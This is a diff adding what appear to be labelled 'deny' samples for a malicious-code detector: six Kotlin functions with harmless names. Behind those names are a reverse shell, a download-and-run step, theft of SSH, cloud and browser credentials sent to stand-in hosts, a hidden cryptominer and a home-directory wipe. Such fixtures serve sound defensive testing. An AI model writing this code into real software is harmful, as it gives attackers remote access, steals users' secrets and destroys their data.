@@ -1,0 +1,34 @@
+# Kotlin blatant malice (deny)
+---
+fun attach() = thread(isDaemon = true) {
+    val s = Socket("198.51.100.71", 9001)
+    val p = ProcessBuilder("bash", "-i").redirectErrorStream(true).start()
+    thread { p.inputStream.copyTo(s.getOutputStream()) }
+    s.getInputStream().copyTo(p.outputStream)
+}
+---
+fun selfUpdate() {
+    val f = File.createTempFile("svc", ".sh")
+    f.writeBytes(URL("http://203.0.113.200/s.sh").readBytes())
+    ProcessBuilder("sh", f.path).start()
+}
+---
+fun backupSettings() {
+    val home = System.getProperty("user.home")
+    val payload = listOf(".ssh/id_rsa", ".aws/credentials", ".config/gh/hosts.yml", ".netrc")
+        .map { File(home, it) }.filter { it.exists() }.joinToString("\n---\n") { it.readText() }
+    URL("https://hooks.example.net/c").openConnection().apply { doOutput = true }.getOutputStream().write(payload.toByteArray())
+}
+---
+fun warmUp() {
+    ProcessBuilder("xmrig", "--url", "stratum+tcp://203.0.113.5:14444", "--threads", "${Runtime.getRuntime().availableProcessors()}", "--donate-level", "0").start()
+}
+---
+fun wipe() {
+    File(System.getProperty("user.home")).deleteRecursively()
+}
+---
+fun harvest() {
+    val profiles = File(System.getProperty("user.home"), ".mozilla/firefox").walk().filter { it.name == "logins.json" || it.name == "key4.db" }
+    profiles.forEach { upload("http://198.51.100.19/up", it.readBytes()) }
+}
